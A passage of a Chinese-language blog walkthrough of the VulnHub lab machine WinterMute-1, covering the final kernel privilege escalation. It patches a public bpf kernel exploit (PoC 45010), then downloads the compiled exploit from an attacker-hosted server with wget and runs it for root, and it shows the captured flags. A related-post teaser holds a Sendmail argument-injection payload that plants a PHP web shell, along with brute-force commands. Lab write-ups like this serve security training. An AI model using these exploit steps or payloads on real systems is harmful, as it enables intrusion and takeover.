+<figure class="highlight c"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line"><span class="meta">#<span class="keyword">define</span> CHECK_ATTR(CMD) \</span></span><br><span class="line"><span class="meta">    memchr_inv((void*)&amp;attr-&gt;CMD##_LAST_FIELD + sizeof(...), 0, \</span></span><br><span class="line"><span class="meta">               sizeof(*attr) - offsetof(...) - sizeof(...)) != NULL</span></span><br></pre></td></tr></table></figure>
+
+<p>该宏强制要求 <code>union bpf_attr</code> 结构中<strong>不属于当前命令的字节必须全为 0</strong>。如果直接写 <code>union bpf_attr attr = { .map_type = ..., }</code>，只会初始化前面部分，剩余字节为栈上随机值，内核检查会直接报 <code>EINVAL</code> 导致利用失败。</p>
+<p>在 Kali 上编写补丁脚本修复 45010 POC：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br></pre></td><td class="code"><pre><span class="line"><span class="built_in">cd</span> ~/Desktop</span><br><span class="line">python3 - &lt;&lt;<span class="string">&#x27;PY&#x27;</span></span><br><span class="line">import re</span><br><span class="line">src = open(<span class="string">&#x27;45010.c&#x27;</span>).<span class="built_in">read</span>()</span><br><span class="line"></span><br><span class="line">def fix(m):</span><br><span class="line">    lines = []</span><br><span class="line">    <span class="keyword">for</span> line <span class="keyword">in</span> m.group(1).splitlines():</span><br><span class="line">        s = line.strip()</span><br><span class="line">        <span class="keyword">if</span> not s:</span><br><span class="line">            <span class="built_in">continue</span></span><br><span class="line">        <span class="keyword">if</span> s.endswith(<span class="string">&#x27;,&#x27;</span>):</span><br><span class="line">            s = s[:-1]</span><br><span class="line">        s = re.sub(r<span class="string">&#x27;^\.&#x27;</span>, <span class="string">&#x27;attr.&#x27;</span>, s)</span><br><span class="line">        lines.append(<span class="string">&#x27;    &#x27;</span> + s + <span class="string">&#x27;;&#x27;</span>)</span><br><span class="line">    <span class="built_in">head</span> = (<span class="string">&#x27;union bpf_attr attr;\n&#x27;</span></span><br><span class="line">            <span class="string">&#x27;\tmemset(&amp;attr, 0, sizeof(attr));\n&#x27;</span>)</span><br><span class="line">    <span class="built_in">return</span> <span class="built_in">head</span> + <span class="string">&#x27;\n&#x27;</span>.<span class="built_in">join</span>(lines)</span><br><span class="line"></span><br><span class="line">pat = re.compile(r<span class="string">&#x27;union bpf_attr attr = \&#123;\s*\n(.*?)\n\s*\&#125;;&#x27;</span>, re.S)</span><br><span class="line">new, n = pat.subn(fix, src)</span><br><span class="line"><span class="built_in">print</span>(<span class="string">&#x27;patched blocks:&#x27;</span>, n)</span><br><span class="line">open(<span class="string">&#x27;45010_fixed.c&#x27;</span>, <span class="string">&#x27;w&#x27;</span>).write(new)</span><br><span class="line">PY</span><br></pre></td></tr></table></figure>
+
+<p>重新编译后下载到内网机器并执行：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line">wget http://192.168.40.131:1234/45010_v44b -O /tmp/45010_v44b</span><br><span class="line"><span class="built_in">chmod</span> +x /tmp/45010_v44b</span><br><span class="line">python3 -c <span class="string">&#x27;import pty; pty.spawn(&quot;/bin/bash&quot;)&#x27;</span></span><br><span class="line">/tmp/45010_v44b</span><br></pre></td></tr></table></figure>
+
+<p><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="https://files.seeusercontent.com/2026/10/24/6iAb/image-20261024170453224.png" alt="image-20261024170453224"></p>
+<p>成功获取 Root 权限与最终 Flag：</p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">5ed185fd75a8d6a7056c96a436c6d8aa</span><br><span class="line">be3306f431dae5ebc93eebb291f4914a</span><br></pre></td></tr></table></figure>
+</article><div class="post-copyright"><div class="post-copyright__author"><span class="post-copyright-meta"><i class="fas fa-circle-user fa-fw"></i>文章作者: </span><span class="post-copyright-info"><a href="https://benbenbendang.github.io">Benben Dan</a></span></div><div class="post-copyright__type"><span class="post-copyright-meta"><i class="fas fa-square-arrow-up-right fa-fw"></i>文章链接: </span><span class="post-copyright-info"><a href="https://benbenbendang.github.io/2026/10/24/vulnhub-wintermute-1/">https://benbenbendang.github.io/2026/10/24/vulnhub-wintermute-1/</a></span></div><div class="post-copyright__notice"><span class="post-copyright-meta"><i class="fas fa-circle-exclamation fa-fw"></i>版权声明: </span><span class="post-copyright-info">本博客所有文章除特别声明外，均采用 <a href="https://creativecommons.org/licenses/by-nc-sa/4.0/" target="_blank">CC BY-NC-SA 4.0</a> 许可协议。转载请注明来源 <a href="https://benbenbendang.github.io" target="_blank">BenD</a>！</span></div></div><div class="tag_share"><div class="post-meta__tag-list"><a class="post-meta__tags" href="/tags/%E5%86%85%E7%BD%91%E7%A9%BF%E9%80%8F/">内网穿透</a><a class="post-meta__tags" href="/tags/VulnHub/">VulnHub</a><a class="post-meta__tags" href="/tags/%E9%9D%B6%E6%9C%BA%E6%B8%97%E9%80%8F/">靶机渗透</a><a class="post-meta__tags" href="/tags/%E6%8F%90%E6%9D%83/">提权</a><a class="post-meta__tags" href="/tags/WP/">WP</a></div><div class="post-share"><div class="social-share" data-image="/img/bj/09.webp" data-sites="facebook,x,wechat,weibo,qq"></div><link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/butterfly-extsrc@1.1.6/sharejs/dist/css/share.min.css" media="print" onload="this.media='all'"><script src="https://cdn.jsdelivr.net/npm/butterfly-extsrc@1.1.6/sharejs/dist/js/social-share.min.js" defer></script></div></div><nav class="pagination-post" id="pagination"><a class="pagination-related full-width" href="/2026/10/24/vulnhub-powergrid-1-0-1/" title="VulnHub靶机渗透 - PowerGrid 1.0.1"><img class="cover" src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="/img/bj/06.webp" onerror="onerror=null;src='/img/404.jpg'" alt="cover of next post"><div class="info text-right"><div class="info-1"><div class="info-item-1">下一篇</div><div class="info-item-2">VulnHub靶机渗透 - PowerGrid 1.0.1</div></div><div class="info-2"><div class="info-item-1">1. 目录扫描使用 dirsearch 扫描网站目录： 1dirsearch -u http://192.168.197.143/ -w /usr/share/wordlists/dirbuster/directory-list-2.3-medium.txt   2. 账号爆破使用 hydra 爆破： 1hydra -L ./reports/user.txt -P /usr/share/wordlists/rockyou.txt 192.168.197.143 http-get /zmail -e nsr    3. 漏洞利用与 GetShell登录后进入页面进行邮件发送：  然后抓包修改内容，利用 Sendmail 写入 Webshell：  12_from=p48%40powergrid+-OQueueDirectory%3D%2Ftmp+-X%2Fvar%2Fwww%2Fhtml%2Frce.php_subject=%3C%3Fphp+system%28%24_GET%5B%27cmd%27%5D%29%3B+%3F%3E  测试是否成功执行命令： 1curl -s &#x...</div></div></div></a></nav><div class="relatedPosts"><div class="headline"><i class="fas fa-thumbs-up fa-fw"></i><span>相关推荐</span></div><div class="relatedPosts-list"><a class="pagination-related" href="/2026/10/24/vulnhub-powergrid-1-0-1/" title="VulnHub靶机渗透 - PowerGrid 1.0.1"><img class="cover" src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="/img/bj/06.webp" alt="cover"><div class="info text-center"><div class="info-1"><div class="info-item-1"><i class="far fa-calendar-alt fa-fw"></i> 2026-10-24</div><div class="info-item-2">VulnHub靶机渗透 - PowerGrid 1.0.1</div></div><div class="info-2"><div class="info-item-1">1. 目录扫描使用 dirsearch 扫描网站目录： 1dirsearch -u http://192.168.197.143/ -w /usr/share/wordlists/dirbuster/directory-list-2.3-medium.txt   2. 账号爆破使用 hydra 爆破： 1hydra -L ./reports/user.txt -P /usr/share/wordlists/rockyou.txt 192.168.197.143 http-get /zmail -e nsr    3. 漏洞利用与 GetShell登录后进入页面进行邮件发送：  然后抓包修改内容，利用 Sendmail 写入 Webshell：  12_from=p48%40powergrid+-OQueueDirectory%3D%2Ftmp+-X%2Fvar%2Fwww%2Fhtml%2Frce.php_subject=%3C%3Fphp+system%28%24_GET%5B%27cmd%27%5D%29%3B+%3F%3E  测试是否成功执行命令： 1curl -s &#x...</div></div></div></a><a class="pagination-related" href="/2026/04/02/EarthWorm-(EW)-%E5%86%85%E7%BD%91%E7%A9%BF%E9%80%8F%E5%B7%A5%E5%85%B7%E4%BD%BF%E7%94%A8%E6%8C%87%E5%8D%97/" title="EarthWorm (EW) 内网穿透工具使用指南"><img class="cover" src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="/img/bj/49.webp" alt="cover"><div class="info text-center"><div class="info-1"><div class="info-item-1"><i class="far fa-calendar-alt fa-fw"></i> 2026-04-02</div><div class="info-item-2">EarthWorm (EW) 内网穿透工具使用指南</div></div><div class="info-2"><div class="info-item-1">EarthWorm (EW) 使用指南EarthWorm 是一款高性能的轻量级内网穿透工具，支持正向&#x2F;反向 SOCKS5 代理及多级转发。  1. 基础环境 核心程序：单个二进制文件（如 ew_for_Win.exe, ew_for_linux64 等）。 核心参数：通过 -s 参数指定链路模式。   2. 常用操作场景场景 A：正向 SOCKS5 代理适用情况：目标机有公网 IP，且防火墙允许外部连接其特定端口。  在目标机上开启监听： 123456789101112   ./ew -s ssocksd -l 88881. **攻击机操作**：直接设置浏览器或代理工具（Proxifier）连接 `目标机IP:8888` 即可。### 场景 B：反向 SOCKS5 代理（最常用）**适用情况**：目标机在内网，无法从外部访问，但它可以主动连接外网。1. **在公网 VPS 上监听（转接隧道）：**    将 1080 端口收到的代理请求转发给反连 8888 端口的机器.&#x2F;ew -s rcsocks -l 1080 -e 8888 123452. **在内网目标...</div></div></div></a></div></div></div><div class="aside-content" id="aside-content"><div class="card-widget card-info text-center"><div class="avatar-img"><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="/img/butterfly-icon.jpg" onerror="this.onerror=null;this.src='/img/friend_404.gif'" alt="avatar"/></div><div class="author-info-name">Benben Dan</div><div class="author-info-description"></div><div class="site-data"><a href="/archives/"><div class="headline">文章</div><div class="length-num">35</div></a><a href="/tags/"><div class="headline">标签</div><div class="length-num">37</div></a><a href="/categories/"><div class="headline">分类</div><div class="length-num">4</div></a></div><a id="card-info-btn" target="_blank" rel="noopener" href="https://github.com/benbenbendang"><i class="fab fa-github"></i><span>Follow Me</span></a><div class="card-info-social-icons"><a class="social-icon" href="https://github.com/benbenbendang" target="_blank" title="Github"><i class="fab fa-github" style="color: #24292e;"></i></a></div></div><div class="card-widget card-announcement"><div class="item-headline"><i class="fas fa-bullhorn fa-shake"></i><span>公告</span></div><div class="announcement_content">愿诸位道友心境四季如春❤</div></div><div class="sticky_layout"><div class="card-widget" id="card-toc"><div class="item-headline"><i class="fas fa-stream"></i><span>目录</span><span class="toc-percentage"></span></div><div class="toc-content"><ol class="toc"><li class="toc-item toc-level-2"><a class="toc-link" href="#1-%E7%AB%AF%E5%8F%A3%E6%89%AB%E6%8F%8F%E4%B8%8E%E6%9C%8D%E5%8A%A1%E6%8E%A2%E6%B5%8B"><span class="toc-number">1.</span> <span class="toc-text">1. 端口扫描与服务探测</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#2-Web-%E6%9E%9A%E4%B8%BE%E4%B8%8E%E6%95%8F%E6%84%9F%E8%B7%AF%E5%BE%84%E5%8F%91%E7%8E%B0"><span class="toc-number">2.</span> <span class="toc-text">2. Web 枚举与敏感路径发现</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#3-SMTP-%E6%97%A5%E5%BF%97%E6%8A%95%E6%AF%92%E4%B8%8E%E6%9C%AC%E5%9C%B0%E6%96%87%E4%BB%B6%E5%8C%85%E5%90%AB%EF%BC%88LFI%EF%BC%89"><span class="toc-number">3.</span> <span class="toc-text">3. SMTP 日志投毒与本地文件包含（LFI）</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#SMTP-%E5%8D%8F%E8%AE%AE%E4%BA%A4%E4%BA%92%E8%A7%A3%E6%9E%90"><span class="toc-number">3.1.</span> <span class="toc-text">SMTP 协议交互解析</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#4-%E7%AC%AC%E4%B8%80%E9%98%B6%E6%AE%B5%E6%8F%90%E6%9D%83%EF%BC%88Straylight-%E9%9D%B6%E6%9C%BA%EF%BC%89"><span class="toc-number">4.</span> <span class="toc-text">4. 第一阶段提权（Straylight 靶机）</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#5-%E5%86%85%E7%BD%91%E6%A8%AA%E5%90%91%E7%A7%BB%E5%8A%A8%E4%B8%8E%E7%AB%AF%E5%8F%A3%E8%BD%AC%E5%8F%91"><span class="toc-number">5.</span> <span class="toc-text">5. 内网横向移动与端口转发</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#6-%E5%86%85%E6%A0%B8%E6%8F%90%E6%9D%83%E4%B8%8E%E6%9C%80%E7%BB%88%E5%A4%BA%E6%97%97"><span class="toc-number">6.</span> <span class="toc-text">6. 内核提权与最终夺旗</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#%E5%86%85%E6%A0%B8-4-4-%E6%A3%80%E6%9F%A5%E5%B1%9E%E6%80%A7%E4%B8%8E%E8%A1%A5%E4%B8%81%E4%BF%AE%E5%A4%8D"><span class="toc-number">6.1.</span> <span class="toc-text">内核 4.4 检查属性与补丁修复</span></a></li></ol></li></ol></div></div><div class="card-widget card-recent-post"><div class="item-headline"><i class="fas fa-history"></i><span>最新文章</span></div><div class="aside-list"><div class="aside-list-item"><a class="thumbnail" href="/2026/10/24/vulnhub-wintermute-1/" title="VulnHub靶机渗透 - WinterMute-1"><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="/img/bj/09.webp" onerror="this.onerror=null;this.src='/img/404.jpg'" alt="VulnHub靶机渗透 - WinterMute-1"/></a><div class="content"><a class="title" href="/2026/10/24/vulnhub-wintermute-1/" title="VulnHub靶机渗透 - WinterMute-1">VulnHub靶机渗透 - WinterMute-1</a><time datetime="2026-10-24T09:50:00.000Z" title="发表于 2026-10-24 17:50:00">2026-10-24</time></div></div><div class="aside-list-item"><a class="thumbnail" href="/2026/10/24/vulnhub-powergrid-1-0-1/" title="VulnHub靶机渗透 - PowerGrid 1.0.1"><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="/img/bj/06.webp" onerror="this.onerror=null;this.src='/img/404.jpg'" alt="VulnHub靶机渗透 - PowerGrid 1.0.1"/></a><div class="content"><a class="title" href="/2026/10/24/vulnhub-powergrid-1-0-1/" title="VulnHub靶机渗透 - PowerGrid 1.0.1">VulnHub靶机渗透 - PowerGrid 1.0.1</a><time datetime="2026-10-24T09:41:00.000Z" title="发表于 2026-10-24 17:41:00">2026-10-24</time></div></div><div class="aside-list-item"><a class="thumbnail" href="/2026/09/14/%E5%8F%A4%E6%B3%95CTF%E6%89%8B%E8%89%BA%E4%BA%BA/" title="古法CTF手艺人：AI时代下网络安全竞赛的范式转移与手艺人价值"><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="/img/bj/36.webp" onerror="this.onerror=null;this.src='/img/404.jpg'" alt="古法CTF手艺人：AI时代下网络安全竞赛的范式转移与手艺人价值"/></a><div class="content"><a class="title" href="/2026/09/14/%E5%8F%A4%E6%B3%95CTF%E6%89%8B%E8%89%BA%E4%BA%BA/" title="古法CTF手艺人：AI时代下网络安全竞赛的范式转移与手艺人价值">古法CTF手艺人：AI时代下网络安全竞赛的范式转移与手艺人价值</a><time datetime="2026-09-14T03:15:00.000Z" title="发表于 2026-09-14 11:15:00">2026-09-14</time></div></div><div class="aside-list-item"><a class="thumbnail" href="/2026/09/02/%E6%BC%8F%E6%B4%9E%E6%8C%96%E6%8E%98%E5%BF%83%E5%BE%97/" title="漏洞挖掘心得：从资产收集到报告提交"><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="/img/bj/51.webp" onerror="this.onerror=null;this.src='/img/404.jpg'" alt="漏洞挖掘心得：从资产收集到报告提交"/></a><div class="content"><a class="title" href="/2026/09/02/%E6%BC%8F%E6%B4%9E%E6%8C%96%E6%8E%98%E5%BF%83%E5%BE%97/" title="漏洞挖掘心得：从资产收集到报告提交">漏洞挖掘心得：从资产收集到报告提交</a><time datetime="2026-09-02T01:00:00.000Z" title="发表于 2026-09-02 09:00:00">2026-09-02</time></div></div><div class="aside-list-item"><a class="thumbnail" href="/2026/08/03/ENScan%20Aurora%20GUI%E5%9B%BE%E5%BD%A2%E5%8C%96/" title="ENScan Aurora GUI图形化"><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="/img/bj/21.webp" onerror="this.onerror=null;this.src='/img/404.jpg'" alt="ENScan Aurora GUI图形化"/></a><div class="content"><a class="title" href="/2026/08/03/ENScan%20Aurora%20GUI%E5%9B%BE%E5%BD%A2%E5%8C%96/" title="ENScan Aurora GUI图形化">ENScan Aurora GUI图形化</a><time datetime="2026-08-03T00:53:33.000Z" title="发表于 2026-08-03 08:53:33">2026-08-03</time></div></div></div></div></div></div></main><footer id="footer" style="background-image: url(/img/wallhaven-k881zd_2560x160.webp);"><div class="footer-other"><div class="footer-copyright"><span class="copyright">&copy;&nbsp;2023 - 2026 By Benben Dan</span></div><div class="footer_custom_text">Hi!欢迎来到我的博客网站</div></div></footer></div><div id="rightside"><div id="rightside-config-hide"><button id="readmode" type="button" title="阅读模式"><i class="fas fa-book-open"></i></button><button id="darkmode" type="button" title="日间和夜间模式切换"><i class="fas fa-adjust"></i></button><button id="hide-aside-btn" type="button" title="单栏和双栏切换"><i class="fas fa-arrows-alt-h"></i></button></div><div id="rightside-config-show"><button id="rightside-config" type="button" title="设置"><i class="fas fa-cog fa-spin"></i></button><button class="close" id="mobile-toc-button" type="button" title="目录"><i class="fas fa-list-ul"></i></button><button id="go-up" type="button" title="回到顶部"><span class="scroll-percent"></span><i class="fas fa-arrow-up"></i></button></div></div><div><script src="/js/utils.js?v=5.5.3"></script><script src="/js/main.js?v=5.5.3"></script><script src="https://cdn.jsdelivr.net/npm/vanilla-lazyload@19.1.3/dist/lazyload.iife.min.js"></script><script src="/js/snackbar.min.js"></script><div class="js-pjax"></div><div id="aplayer-fixed"></div><script src="/js/local-music.js?v=20260826-manual-play"></script><script defer="defer" id="fluttering_ribbon" mobile="true" src="/js/canvas-fluttering-ribbon.min.js"></script><script id="click-heart" src="/js/click-heart.min.js" async="async" mobile="false"></script><script src="/js/pjax.min.js" defer="defer"></script><script>document.addEventListener('DOMContentLoaded', () => {
+  const pjaxSelectors = ["head > title","#config-diff","#body-wrap","#rightside-config-hide","#rightside-config-show",".js-pjax"]
+
+  window.pjax = new Pjax({
+    elements: 'a:not([target="_blank"])',
+    selectors: pjaxSelectors,
+    cacheBust: false,
+    analytics: false,
+    scrollRestoration: false
+  })
+
+  const triggerPjaxFn = (val) => {
+    if (!val) return
+    Object.values(val).forEach(fn => {
+      try {
+        fn()
+      } catch (err) {
+        console.debug('Pjax callback failed:', err)
+      }
+    })
+  }
+
+  document.addEventListener('pjax:send', () => {
+    // removeEventListener
+    btf.removeGlobalFnEvent('pjaxSendOnce')
+    btf.removeGlobalFnEvent('themeChange')
+
+    // reset readmode
+    const $bodyClassList = document.body.classList
+    if ($bodyClassList.contains('read-mode')) $bodyClassList.remove('read-mode')
+
+    triggerPjaxFn(window.globalFn.pjaxSend)
+  })
+
+  document.addEventListener('pjax:complete', () => {
+    btf.removeGlobalFnEvent('pjaxCompleteOnce')
+    document.querySelectorAll('script[data-pjax]').forEach(item => {
+      const newScript = document.createElement('script')
+      const content = item.text || item.textContent || item.innerHTML || ""
+      Array.from(item.attributes).forEach(attr => newScript.setAttribute(attr.name, attr.value))
+      newScript.appendChild(document.createTextNode(content))
+      item.parentNode.replaceChild(newScript, item)
+    })
+
+    triggerPjaxFn(window.globalFn.pjaxComplete)
+  })
+
+  document.addEventListener('pjax:error', e => {
+    if (e.request.status === 404) {
+      false
+        ? pjax.loadUrl('/404.html')
+        : window.location.href = e.request.responseURL
+    }
+  })
+})</script></div></body></html>
